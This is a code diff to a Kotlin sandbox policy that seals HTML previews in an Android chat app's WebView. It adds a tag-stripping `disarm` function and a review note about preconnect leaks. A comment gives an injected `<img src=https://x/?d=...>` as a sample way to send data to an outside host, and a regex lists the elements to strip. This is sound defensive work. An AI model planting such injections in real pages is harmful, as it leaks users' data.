@@ -4,6 +4,8 @@
 // injected `<img src=https://x/?d=...>` could send data out. Every decision about what a page may load or follow
 // lives here, pure, so a typo fails a test instead of quietly un-sealing the preview.
 // Confidence: 0.85 (pure and pinned; that the WebView obeys it is for the instrumented canary, not yet run).
+// Review: Kev + claude-fable-5.2, 2026-12-16 — the canary ran on the emulator and a sealed page made two
+// connections through `<link rel="preconnect">`. [disarm] is the fourth layer; the canary names each channel.
 package app.m1k3.ai.domain.chat.artifact
 
 /**
@@ -12,6 +14,7 @@ package app.m1k3.ai.domain.chat.artifact
  *  1. The view turns JavaScript off and blocks network loads (the view's job; pinned by a source scan).
  *  2. [allowsRequest] answers every sub-resource request: only the inert `about:` and `data:` schemes pass.
  *  3. [CONTENT_SECURITY_POLICY] and [sealHead] lead every document, closing what a request filter misses.
+ *  4. [disarm] takes out the elements none of those are asked about (a preconnect; a frame's own document).
  *
  * [allowsNavigation] is the top-level allowlist: a tapped link goes nowhere but within the page.
  */
@@ -33,8 +36,11 @@ object ArtifactSandboxPolicy {
      */
     val dnsPrefetchOffMetaTag: String = "<meta http-equiv=\"x-dns-prefetch-control\" content=\"off\">"
 
-    /** What leads every document, before any byte the page wrote: the CSP, then DNS prefetch off. */
-    val sealHead: String = cspMetaTag + "\n" + dnsPrefetchOffMetaTag
+    /** The page sized to the phone: the page's own viewport is taken out with its other metas ([disarm]). */
+    val viewportMetaTag: String = "<meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">"
+
+    /** What leads every document, before any byte the page wrote: the CSP, DNS prefetch off, then the viewport. */
+    val sealHead: String = cspMetaTag + "\n" + dnsPrefetchOffMetaTag + "\n" + viewportMetaTag
 
     /** Whether a sub-resource request (image, stylesheet, font, frame, fetch...) may be answered: only `about:` and `data:`. */
     fun allowsRequest(url: String): Boolean {
@@ -55,6 +61,30 @@ object ArtifactSandboxPolicy {
             else -> false
         }
     }
+
+    /**
+     * [html] without the elements nothing else here can stop. A `<link rel="preconnect">` makes the WebView open
+     * a connection of its own accord: the request filter, the network block and the CSP are never asked (the
+     * canary on the emulator, 2026-12-16: two connections from a sealed page). So no `<link>` is left at all,
+     * nor anything that holds a document of its own, whose words this would never read (`<iframe srcdoc>`,
+     * `<object>`, `<embed>`, frames), nor `<base>`, nor any `<meta>` the page wrote (a refresh, or a header by
+     * another name); the seal's own are added after this.
+     *
+     * What is cut runs from the tag's name to the first `>`, and a space is left in its place and the cut is
+     * repeated until nothing changes, so two halves cannot close up into a tag (`<li<link>nk`). A tag the parser
+     * would read further (a `>` inside a quoted attribute) is cut short, and what is left of it is words.
+     */
+    fun disarm(html: String): String {
+        var page = html
+        while (true) {
+            val cut = DISARMED.replace(page, " ")
+            if (cut == page) return page
+            page = cut
+        }
+    }
+
+    private val DISARMED =
+        Regex("</?(?:link|meta|base|iframe|frame|frameset|object|embed|applet|portal|fencedframe)(?![a-z0-9-])[^>]*>?", RegexOption.IGNORE_CASE)
 
     /** What a browser reads before the scheme: leading blanks and control characters go, and so does any tab or line break inside. */
     private fun normalised(url: String): String =
